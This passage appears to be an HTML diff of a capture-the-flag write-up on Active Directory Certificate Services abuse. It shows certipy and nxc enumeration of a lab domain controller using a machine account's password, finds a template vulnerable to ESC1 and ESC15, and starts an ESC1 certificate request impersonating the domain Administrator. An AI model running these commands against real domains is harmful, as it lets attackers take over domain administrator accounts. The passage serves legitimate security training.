-<figure class="highlight bash is-terminal is-folded" style="--fold-lines:30"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>nxc ldap 10.244.0.10 -u <span class="string">&#x27;dator$&#x27;</span> -p <span class="string">&#x27;vy6A8VGpN7gMxZ&#x27;</span> -M certipy-find</span><br><span class="line is-out">LDAP        10.244.0.10     389    DC01             [*] Windows 11 / Server 2025 Build 26100 (name:DC01) (domain:hack.lu) (signing:Enforced) (channel binding:When Supported)</span><br><span class="line is-out">LDAP        10.244.0.10     389    DC01             [+] hack.lu\dator$:vy6A8VGpN7gMxZ</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01             Certificate Authorities</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01               0</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 CA Name                             : hack-DC01-CA</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 DNS Name                            : DC01.hack.lu</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 Certificate Subject                 : CN=hack-DC01-CA, DC=hack, DC=lu</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 Certificate Serial Number           : 49A6DF796B66B08746F83C67B8A882D3</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 Certificate Validity Start          : 2025-10-08 14:46:23+00:00</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 Certificate Validity End            : 2030-10-08 14:55:34+00:00</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 Web Enrollment</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                   HTTP</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                     Enabled                         : False</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                   HTTPS</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                     Enabled                         : False</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 User Specified SAN                  : Disabled</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 Request Disposition                 : Issue</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 Enforce Encryption <span class="keyword">for</span> Requests     : Enabled</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 Active Policy                       : CertificateAuthority_MicrosoftDefault.Policy</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 Permissions</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                   Owner                             : HACK.LU\Administrators</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                   Access Rights</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                     ManageCa                        : HACK.LU\Administrators</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                                                       HACK.LU\Domänadministratörer</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                                                       HACK.LU\Företagsadministratörer</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                     ManageCertificates              : HACK.LU\Administrators</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                                                       HACK.LU\Domänadministratörer</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                                                       HACK.LU\Företagsadministratörer</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                     Enroll                          : HACK.LU\Authenticated Users</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01             Certificate Templates</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01               0</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 Template Name                       : köttbullar</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 Display Name                        : köttbullar</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 Certificate Authorities             : hack-DC01-CA</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 Enabled                             : True</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 Client Authentication               : True</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 Enrollment Agent                    : False</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 Any Purpose                         : False</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 Enrollee Supplies Subject           : True</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 Certificate Name Flag               : EnrolleeSuppliesSubject</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 Enrollment Flag                     : AutoEnrollment</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 Extended Key Usage                  : Server Authentication</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                                                       Client Authentication</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 Requires Manager Approval           : False</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 Requires Key Archival               : False</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 Authorized Signatures Required      : 0</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 Schema Version                      : 1</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 Validity Period                     : 1 year</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 Renewal Period                      : 6 weeks</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 Minimum RSA Key Length              : 2048</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 Template Created                    : 2025-10-08T14:59:46+00:00</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 Template Last Modified              : 2025-10-08T14:59:46+00:00</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 Permissions</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                   Enrollment Permissions</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                     Enrollment Rights               : HACK.LU\Domändatorer</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                   Object Control Permissions</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                     Owner                           : HACK.LU\Företagsadministratörer</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                     Full Control Principals         : HACK.LU\Domänadministratörer</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                                                       HACK.LU\Local System</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                                                       HACK.LU\Företagsadministratörer</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                     Write Owner Principals          : HACK.LU\Domänadministratörer</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                                                       HACK.LU\Local System</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                                                       HACK.LU\Företagsadministratörer</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                     Write Dacl Principals           : HACK.LU\Domänadministratörer</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                                                       HACK.LU\Local System</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                                                       HACK.LU\Företagsadministratörer</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 [+] User Enrollable Principals      : HACK.LU\Domändatorer</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 [!] Vulnerabilities</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                   ESC1                              : Enrollee supplies subject and template allows client authentication.</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                   ESC15                             : Enrollee supplies subject and schema version is 1.</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                 [*] Remarks</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                   ESC15                             : Only applicable <span class="keyword">if</span> the environment has not been patched. See CVE-2024-49019 or the wiki <span class="keyword">for</span> more details.</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                   ESC2 Target Template              : Template can be targeted as part of ESC2 exploitation. This is not a vulnerability by itself. See the wiki <span class="keyword">for</span> more details. Template has schema version 1.</span><br><span class="line is-out">CERTIPY-... 10.244.0.10     389    DC01                   ESC3 Target Template              : Template can be targeted as part of ESC3 exploitation. This is not a vulnerability by itself. See the wiki <span class="keyword">for</span> more details. Template has schema version 1.</span><br></pre></td></tr></table></div><div class="code-expand"><button type="button" aria-expanded="false" data-expand-code data-label="Show all 75 lines">Show all 75 lines</button></div></figure>
+<figure class="highlight bash is-terminal is-folded" style="--fold-lines:30"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>nxc ldap 10.244.0.10 -u &#x27;dator$&#x27; -p &#x27;vy6A8VGpN7gMxZ&#x27; -M certipy-find</span>
+LDAP        10.244.0.10     389    DC01             [*] Windows 11 / Server 2025 Build 26100 (name:DC01) (domain:hack.lu) (signing:Enforced) (channel binding:When Supported)
+LDAP        10.244.0.10     389    DC01             [+] hack.lu\dator$:vy6A8VGpN7gMxZ
+CERTIPY-... 10.244.0.10     389    DC01             Certificate Authorities
+CERTIPY-... 10.244.0.10     389    DC01               0
+CERTIPY-... 10.244.0.10     389    DC01                 CA Name                             : hack-DC01-CA
+CERTIPY-... 10.244.0.10     389    DC01                 DNS Name                            : DC01.hack.lu
+CERTIPY-... 10.244.0.10     389    DC01                 Certificate Subject                 : CN=hack-DC01-CA, DC=hack, DC=lu
+CERTIPY-... 10.244.0.10     389    DC01                 Certificate Serial Number           : 49A6DF796B66B08746F83C67B8A882D3
+CERTIPY-... 10.244.0.10     389    DC01                 Certificate Validity Start          : 2025-10-08 14:46:23+00:00
+CERTIPY-... 10.244.0.10     389    DC01                 Certificate Validity End            : 2030-10-08 14:55:34+00:00
+CERTIPY-... 10.244.0.10     389    DC01                 Web Enrollment
+CERTIPY-... 10.244.0.10     389    DC01                   HTTP
+CERTIPY-... 10.244.0.10     389    DC01                     Enabled                         : False
+CERTIPY-... 10.244.0.10     389    DC01                   HTTPS
+CERTIPY-... 10.244.0.10     389    DC01                     Enabled                         : False
+CERTIPY-... 10.244.0.10     389    DC01                 User Specified SAN                  : Disabled
+CERTIPY-... 10.244.0.10     389    DC01                 Request Disposition                 : Issue
+CERTIPY-... 10.244.0.10     389    DC01                 Enforce Encryption for Requests     : Enabled
+CERTIPY-... 10.244.0.10     389    DC01                 Active Policy                       : CertificateAuthority_MicrosoftDefault.Policy
+CERTIPY-... 10.244.0.10     389    DC01                 Permissions
+CERTIPY-... 10.244.0.10     389    DC01                   Owner                             : HACK.LU\Administrators
+CERTIPY-... 10.244.0.10     389    DC01                   Access Rights
+CERTIPY-... 10.244.0.10     389    DC01                     ManageCa                        : HACK.LU\Administrators
+CERTIPY-... 10.244.0.10     389    DC01                                                       HACK.LU\Domänadministratörer
+CERTIPY-... 10.244.0.10     389    DC01                                                       HACK.LU\Företagsadministratörer
+CERTIPY-... 10.244.0.10     389    DC01                     ManageCertificates              : HACK.LU\Administrators
+CERTIPY-... 10.244.0.10     389    DC01                                                       HACK.LU\Domänadministratörer
+CERTIPY-... 10.244.0.10     389    DC01                                                       HACK.LU\Företagsadministratörer
+CERTIPY-... 10.244.0.10     389    DC01                     Enroll                          : HACK.LU\Authenticated Users
+CERTIPY-... 10.244.0.10     389    DC01             Certificate Templates
+CERTIPY-... 10.244.0.10     389    DC01               0
+CERTIPY-... 10.244.0.10     389    DC01                 Template Name                       : köttbullar
+CERTIPY-... 10.244.0.10     389    DC01                 Display Name                        : köttbullar
+CERTIPY-... 10.244.0.10     389    DC01                 Certificate Authorities             : hack-DC01-CA
+CERTIPY-... 10.244.0.10     389    DC01                 Enabled                             : True
+CERTIPY-... 10.244.0.10     389    DC01                 Client Authentication               : True
+CERTIPY-... 10.244.0.10     389    DC01                 Enrollment Agent                    : False
+CERTIPY-... 10.244.0.10     389    DC01                 Any Purpose                         : False
+CERTIPY-... 10.244.0.10     389    DC01                 Enrollee Supplies Subject           : True
+CERTIPY-... 10.244.0.10     389    DC01                 Certificate Name Flag               : EnrolleeSuppliesSubject
+CERTIPY-... 10.244.0.10     389    DC01                 Enrollment Flag                     : AutoEnrollment
+CERTIPY-... 10.244.0.10     389    DC01                 Extended Key Usage                  : Server Authentication
+CERTIPY-... 10.244.0.10     389    DC01                                                       Client Authentication
+CERTIPY-... 10.244.0.10     389    DC01                 Requires Manager Approval           : False
+CERTIPY-... 10.244.0.10     389    DC01                 Requires Key Archival               : False
+CERTIPY-... 10.244.0.10     389    DC01                 Authorized Signatures Required      : 0
+CERTIPY-... 10.244.0.10     389    DC01                 Schema Version                      : 1
+CERTIPY-... 10.244.0.10     389    DC01                 Validity Period                     : 1 year
+CERTIPY-... 10.244.0.10     389    DC01                 Renewal Period                      : 6 weeks
+CERTIPY-... 10.244.0.10     389    DC01                 Minimum RSA Key Length              : 2048
+CERTIPY-... 10.244.0.10     389    DC01                 Template Created                    : 2025-10-08T14:59:46+00:00
+CERTIPY-... 10.244.0.10     389    DC01                 Template Last Modified              : 2025-10-08T14:59:46+00:00
+CERTIPY-... 10.244.0.10     389    DC01                 Permissions
+CERTIPY-... 10.244.0.10     389    DC01                   Enrollment Permissions
+CERTIPY-... 10.244.0.10     389    DC01                     Enrollment Rights               : HACK.LU\Domändatorer
+CERTIPY-... 10.244.0.10     389    DC01                   Object Control Permissions
+CERTIPY-... 10.244.0.10     389    DC01                     Owner                           : HACK.LU\Företagsadministratörer
+CERTIPY-... 10.244.0.10     389    DC01                     Full Control Principals         : HACK.LU\Domänadministratörer
+CERTIPY-... 10.244.0.10     389    DC01                                                       HACK.LU\Local System
+CERTIPY-... 10.244.0.10     389    DC01                                                       HACK.LU\Företagsadministratörer
+CERTIPY-... 10.244.0.10     389    DC01                     Write Owner Principals          : HACK.LU\Domänadministratörer
+CERTIPY-... 10.244.0.10     389    DC01                                                       HACK.LU\Local System
+CERTIPY-... 10.244.0.10     389    DC01                                                       HACK.LU\Företagsadministratörer
+CERTIPY-... 10.244.0.10     389    DC01                     Write Dacl Principals           : HACK.LU\Domänadministratörer
+CERTIPY-... 10.244.0.10     389    DC01                                                       HACK.LU\Local System
+CERTIPY-... 10.244.0.10     389    DC01                                                       HACK.LU\Företagsadministratörer
+CERTIPY-... 10.244.0.10     389    DC01                 [+] User Enrollable Principals      : HACK.LU\Domändatorer
+CERTIPY-... 10.244.0.10     389    DC01                 [!] Vulnerabilities
+CERTIPY-... 10.244.0.10     389    DC01                   ESC1                              : Enrollee supplies subject and template allows client authentication.
+CERTIPY-... 10.244.0.10     389    DC01                   ESC15                             : Enrollee supplies subject and schema version is 1.
+CERTIPY-... 10.244.0.10     389    DC01                 [*] Remarks
+CERTIPY-... 10.244.0.10     389    DC01                   ESC15                             : Only applicable if the environment has not been patched. See CVE-2024-49019 or the wiki for more details.
+CERTIPY-... 10.244.0.10     389    DC01                   ESC2 Target Template              : Template can be targeted as part of ESC2 exploitation. This is not a vulnerability by itself. See the wiki for more details. Template has schema version 1.
+CERTIPY-... 10.244.0.10     389    DC01                   ESC3 Target Template              : Template can be targeted as part of ESC3 exploitation. This is not a vulnerability by itself. See the wiki for more details. Template has schema version 1.</pre></div><div class="code-expand"><button type="button" aria-expanded="false" data-expand-code data-label="Show all 75 lines">Show all 75 lines</button></div></figure>
 <p>We can also do the same thing using certipy</p>
-<figure class="highlight bash is-terminal is-folded" style="--fold-lines:30"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>certipy find -u <span class="string">&#x27;dator$@hack.lu&#x27;</span> -p <span class="string">&#x27;vy6A8VGpN7gMxZ&#x27;</span> -dc-ip 10.244.0.10 -target dc01.hack.lu -enabled -vulnerable -stdout</span><br><span class="line is-out">Certipy v5.0.3 - by Oliver Lyak (ly4k)</span><br><span class="line is-out"></span><br><span class="line is-out">[*] Finding certificate templates</span><br><span class="line is-out">[*] Found 34 certificate templates</span><br><span class="line is-out">[*] Finding certificate authorities</span><br><span class="line is-out">[*] Found 1 certificate authority</span><br><span class="line is-out">[*] Found 12 enabled certificate templates</span><br><span class="line is-out">[*] Finding issuance policies</span><br><span class="line is-out">[*] Found 14 issuance policies</span><br><span class="line is-out">[*] Found 0 OIDs linked to templates</span><br><span class="line is-out">[*] Retrieving CA configuration <span class="keyword">for</span> <span class="string">&#x27;hack-DC01-CA&#x27;</span> via RRP</span><br><span class="line is-out">[*] Successfully retrieved CA configuration <span class="keyword">for</span> <span class="string">&#x27;hack-DC01-CA&#x27;</span></span><br><span class="line is-out">[*] Checking web enrollment <span class="keyword">for</span> CA <span class="string">&#x27;hack-DC01-CA&#x27;</span> @ <span class="string">&#x27;DC01.hack.lu&#x27;</span></span><br><span class="line is-out">[!] Error checking web enrollment: [Errno 104] Connection reset by peer</span><br><span class="line is-out">[!] Use -debug to <span class="built_in">print</span> a stacktrace</span><br><span class="line is-out">[*] Enumeration output:</span><br><span class="line is-out">Certificate Authorities</span><br><span class="line is-out">  0</span><br><span class="line is-out">    CA Name                             : hack-DC01-CA</span><br><span class="line is-out">    DNS Name                            : DC01.hack.lu</span><br><span class="line is-out">    Certificate Subject                 : CN=hack-DC01-CA, DC=hack, DC=lu</span><br><span class="line is-out">    Certificate Serial Number           : 49A6DF796B66B08746F83C67B8A882D3</span><br><span class="line is-out">    Certificate Validity Start          : 2025-10-08 14:46:23+00:00</span><br><span class="line is-out">    Certificate Validity End            : 2030-10-08 14:55:34+00:00</span><br><span class="line is-out">    Web Enrollment</span><br><span class="line is-out">      HTTP</span><br><span class="line is-out">        Enabled                         : False</span><br><span class="line is-out">      HTTPS</span><br><span class="line is-out">        Enabled                         : False</span><br><span class="line is-out">    User Specified SAN                  : Disabled</span><br><span class="line is-out">    Request Disposition                 : Issue</span><br><span class="line is-out">    Enforce Encryption <span class="keyword">for</span> Requests     : Enabled</span><br><span class="line is-out">    Active Policy                       : CertificateAuthority_MicrosoftDefault.Policy</span><br><span class="line is-out">    Permissions</span><br><span class="line is-out">      Owner                             : HACK.LU\Administrators</span><br><span class="line is-out">      Access Rights</span><br><span class="line is-out">        ManageCa                        : HACK.LU\Administrators</span><br><span class="line is-out">                                          HACK.LU\Domänadministratörer</span><br><span class="line is-out">                                          HACK.LU\Företagsadministratörer</span><br><span class="line is-out">        ManageCertificates              : HACK.LU\Administrators</span><br><span class="line is-out">                                          HACK.LU\Domänadministratörer</span><br><span class="line is-out">                                          HACK.LU\Företagsadministratörer</span><br><span class="line is-out">        Enroll                          : HACK.LU\Authenticated Users</span><br><span class="line is-out">Certificate Templates</span><br><span class="line is-out">  0</span><br><span class="line is-out">    Template Name                       : köttbullar</span><br><span class="line is-out">    Display Name                        : köttbullar</span><br><span class="line is-out">    Certificate Authorities             : hack-DC01-CA</span><br><span class="line is-out">    Enabled                             : True</span><br><span class="line is-out">    Client Authentication               : True</span><br><span class="line is-out">    Enrollment Agent                    : False</span><br><span class="line is-out">    Any Purpose                         : False</span><br><span class="line is-out">    Enrollee Supplies Subject           : True</span><br><span class="line is-out">    Certificate Name Flag               : EnrolleeSuppliesSubject</span><br><span class="line is-out">    Enrollment Flag                     : AutoEnrollment</span><br><span class="line is-out">    Extended Key Usage                  : Server Authentication</span><br><span class="line is-out">                                          Client Authentication</span><br><span class="line is-out">    Requires Manager Approval           : False</span><br><span class="line is-out">    Requires Key Archival               : False</span><br><span class="line is-out">    Authorized Signatures Required      : 0</span><br><span class="line is-out">    Schema Version                      : 1</span><br><span class="line is-out">    Validity Period                     : 1 year</span><br><span class="line is-out">    Renewal Period                      : 6 weeks</span><br><span class="line is-out">    Minimum RSA Key Length              : 2048</span><br><span class="line is-out">    Template Created                    : 2025-10-08T14:59:46+00:00</span><br><span class="line is-out">    Template Last Modified              : 2025-10-08T14:59:46+00:00</span><br><span class="line is-out">    Permissions</span><br><span class="line is-out">      Enrollment Permissions</span><br><span class="line is-out">        Enrollment Rights               : HACK.LU\Domändatorer</span><br><span class="line is-out">      Object Control Permissions</span><br><span class="line is-out">        Owner                           : HACK.LU\Företagsadministratörer</span><br><span class="line is-out">        Full Control Principals         : HACK.LU\Domänadministratörer</span><br><span class="line is-out">                                          HACK.LU\Local System</span><br><span class="line is-out">                                          HACK.LU\Företagsadministratörer</span><br><span class="line is-out">        Write Owner Principals          : HACK.LU\Domänadministratörer</span><br><span class="line is-out">                                          HACK.LU\Local System</span><br><span class="line is-out">                                          HACK.LU\Företagsadministratörer</span><br><span class="line is-out">        Write Dacl Principals           : HACK.LU\Domänadministratörer</span><br><span class="line is-out">                                          HACK.LU\Local System</span><br><span class="line is-out">                                          HACK.LU\Företagsadministratörer</span><br><span class="line is-out">    [+] User Enrollable Principals      : HACK.LU\Domändatorer</span><br><span class="line is-out">    [!] Vulnerabilities</span><br><span class="line is-out">      ESC1                              : Enrollee supplies subject and template allows client authentication.</span><br><span class="line is-out">      ESC15                             : Enrollee supplies subject and schema version is 1.</span><br><span class="line is-out">    [*] Remarks</span><br><span class="line is-out">      ESC15                             : Only applicable <span class="keyword">if</span> the environment has not been patched. See CVE-2024-49019 or the wiki <span class="keyword">for</span> more details.</span><br><span class="line is-out">      ESC2 Target Template              : Template can be targeted as part of ESC2 exploitation. This is not a vulnerability by itself. See the wiki <span class="keyword">for</span> more details. Template has schema version 1.</span><br><span class="line is-out">      ESC3 Target Template              : Template can be targeted as part of ESC3 exploitation. This is not a vulnerability by itself. See the wiki <span class="keyword">for</span> more details. Template has schema version 1.</span><br></pre></td></tr></table></div><div class="code-expand"><button type="button" aria-expanded="false" data-expand-code data-label="Show all 89 lines">Show all 89 lines</button></div></figure>
+<figure class="highlight bash is-terminal is-folded" style="--fold-lines:30"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>certipy find -u &#x27;dator$@hack.lu&#x27; -p &#x27;vy6A8VGpN7gMxZ&#x27; -dc-ip 10.244.0.10 -target dc01.hack.lu -enabled -vulnerable -stdout</span>
+Certipy v5.0.3 - by Oliver Lyak (ly4k)
+
+[*] Finding certificate templates
+[*] Found 34 certificate templates
+[*] Finding certificate authorities
+[*] Found 1 certificate authority
+[*] Found 12 enabled certificate templates
+[*] Finding issuance policies
+[*] Found 14 issuance policies
+[*] Found 0 OIDs linked to templates
+[*] Retrieving CA configuration for &#x27;hack-DC01-CA&#x27; via RRP
+[*] Successfully retrieved CA configuration for &#x27;hack-DC01-CA&#x27;
+[*] Checking web enrollment for CA &#x27;hack-DC01-CA&#x27; @ &#x27;DC01.hack.lu&#x27;
+[!] Error checking web enrollment: [Errno 104] Connection reset by peer
+[!] Use -debug to print a stacktrace
+[*] Enumeration output:
+Certificate Authorities
+  0
+    CA Name                             : hack-DC01-CA
+    DNS Name                            : DC01.hack.lu
+    Certificate Subject                 : CN=hack-DC01-CA, DC=hack, DC=lu
+    Certificate Serial Number           : 49A6DF796B66B08746F83C67B8A882D3
+    Certificate Validity Start          : 2025-10-08 14:46:23+00:00
+    Certificate Validity End            : 2030-10-08 14:55:34+00:00
+    Web Enrollment
+      HTTP
+        Enabled                         : False
+      HTTPS
+        Enabled                         : False
+    User Specified SAN                  : Disabled
+    Request Disposition                 : Issue
+    Enforce Encryption for Requests     : Enabled
+    Active Policy                       : CertificateAuthority_MicrosoftDefault.Policy
+    Permissions
+      Owner                             : HACK.LU\Administrators
+      Access Rights
+        ManageCa                        : HACK.LU\Administrators
+                                          HACK.LU\Domänadministratörer
+                                          HACK.LU\Företagsadministratörer
+        ManageCertificates              : HACK.LU\Administrators
+                                          HACK.LU\Domänadministratörer
+                                          HACK.LU\Företagsadministratörer
+        Enroll                          : HACK.LU\Authenticated Users
+Certificate Templates
+  0
+    Template Name                       : köttbullar
+    Display Name                        : köttbullar
+    Certificate Authorities             : hack-DC01-CA
+    Enabled                             : True
+    Client Authentication               : True
+    Enrollment Agent                    : False
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : True
+    Certificate Name Flag               : EnrolleeSuppliesSubject
+    Enrollment Flag                     : AutoEnrollment
+    Extended Key Usage                  : Server Authentication
+                                          Client Authentication
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 1
+    Validity Period                     : 1 year
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2025-10-08T14:59:46+00:00
+    Template Last Modified              : 2025-10-08T14:59:46+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : HACK.LU\Domändatorer
+      Object Control Permissions
+        Owner                           : HACK.LU\Företagsadministratörer
+        Full Control Principals         : HACK.LU\Domänadministratörer
+                                          HACK.LU\Local System
+                                          HACK.LU\Företagsadministratörer
+        Write Owner Principals          : HACK.LU\Domänadministratörer
+                                          HACK.LU\Local System
+                                          HACK.LU\Företagsadministratörer
+        Write Dacl Principals           : HACK.LU\Domänadministratörer
+                                          HACK.LU\Local System
+                                          HACK.LU\Företagsadministratörer
+    [+] User Enrollable Principals      : HACK.LU\Domändatorer
+    [!] Vulnerabilities
+      ESC1                              : Enrollee supplies subject and template allows client authentication.
+      ESC15                             : Enrollee supplies subject and schema version is 1.
+    [*] Remarks
+      ESC15                             : Only applicable if the environment has not been patched. See CVE-2024-49019 or the wiki for more details.
+      ESC2 Target Template              : Template can be targeted as part of ESC2 exploitation. This is not a vulnerability by itself. See the wiki for more details. Template has schema version 1.
+      ESC3 Target Template              : Template can be targeted as part of ESC3 exploitation. This is not a vulnerability by itself. See the wiki for more details. Template has schema version 1.</pre></div><div class="code-expand"><button type="button" aria-expanded="false" data-expand-code data-label="Show all 89 lines">Show all 89 lines</button></div></figure>
 <p>As you can see from the output of both tools, the <code class="nb">köttbullar</code> template is vulnerable to ESC1 and ESC15. In this writeup we will exploit both</p>
 <h3 id="ESC1"><a href="#ESC1" class="headerlink" title="ESC1"></a>ESC1</h3><p><a target="_blank" rel="noopener" href="https://github.com/ly4k/Certipy/wiki/06-%E2%80%90-Privilege-Escalation#esc1-enrollee-supplied-subject-for-client-authentication">certipy wiki</a> is a nice place to find more information about ESC1 and the commands to exploit it. I also created a <a href="https://seriotonctf.github.io/ADCS-Attacks-with-Certipy/">cheatsheet for ADCS</a> that includes all the commands to exploit each escalation. More ADCS resources are listed in the resources section at the end of this writeup</p>
-<figure class="highlight bash is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>certipy req -u <span class="string">&#x27;dator$&#x27;</span> -p <span class="string">&#x27;vy6A8VGpN7gMxZ&#x27;</span> -ca hack-DC01-CA -target dc01.hack.lu -template <span class="string">&#x27;köttbullar&#x27;</span> -upn <span class="string">&#x27;Administrator&#x27;</span> -sid S-1-5-21-215134972-1129381140-2588549801-500 -dc-ip 10.244.0.10</span><br><span class="line is-out">Certipy v5.0.3 - by Oliver Lyak (ly4k)</span><br><span class="line is-out"></span><br><span class="line is-out">[*] Requesting certificate via RPC</span><br><span class="line is-out">[*] Request ID is 5</span><br><span class="line is-out">[*] Successfully requested certificate</span><br><span class="line is-out">[*] Got certificate with UPN <span class="string">&#x27;Administrator&#x27;</span></span><br><span class="line is-out">[*] Certificate object SID is <span class="string">&#x27;S-1-5-21-215134972-1129381140-2588549801-500&#x27;</span></span><br><span class="line is-out">[*] Saving certificate and private key to <span 